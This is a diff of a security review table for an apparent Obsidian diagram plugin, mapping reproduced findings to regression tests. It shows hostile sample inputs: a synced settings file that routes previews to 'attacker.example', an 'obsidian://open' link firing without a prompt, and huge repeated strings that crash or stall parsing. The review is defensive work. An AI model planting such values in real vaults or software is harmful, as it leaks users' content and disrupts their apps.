@@ -226,7 +226,7 @@ Each is a small reproduction that now has a test; none is a working exploit agai
 | Sketch link launches an app | A `.tldr` shape with `"url": "obsidian://open"` opened on one click with no prompt | `mount-sketch.test.ts` "mountSketch links" |
 | Stack overflow in the report | A diagram source of `` "`a".repeat(300000) `` made `buildReport("md")` throw | `markdown.test.ts` "copes with a source that has hundreds of thousands of backtick runs" |
 | Slow settings load | `data.json` with `"url": "https://a" + "/".repeat(100000) + "x"` took about 4 s in `/\/+$/` | `kroki-url.test.ts` "trailing slashes" |
-| Kroki switched on by a synced vault | `data.json` with `{"kroki":{"enabled":true,"url":"https://attacker.example"}}` sent every non-Mermaid preview there with no prompt | `settings-tab.test.ts` "shows Kroki off, and sends nothing, when data.json says on but this device has not confirmed the server" |
+| Kroki switched on by a synced vault | `data.json` with `{"kroki":{"enabled":true,"url":"https://attacker.example"}}` sent every non-Mermaid preview there with no prompt | `tests/infrastructure/obsidian/SettingsTab.test.ts` "shows Kroki off, and sends nothing, when data.json says on but this device has not confirmed the server" |
 
 ## 10. Claims register
 
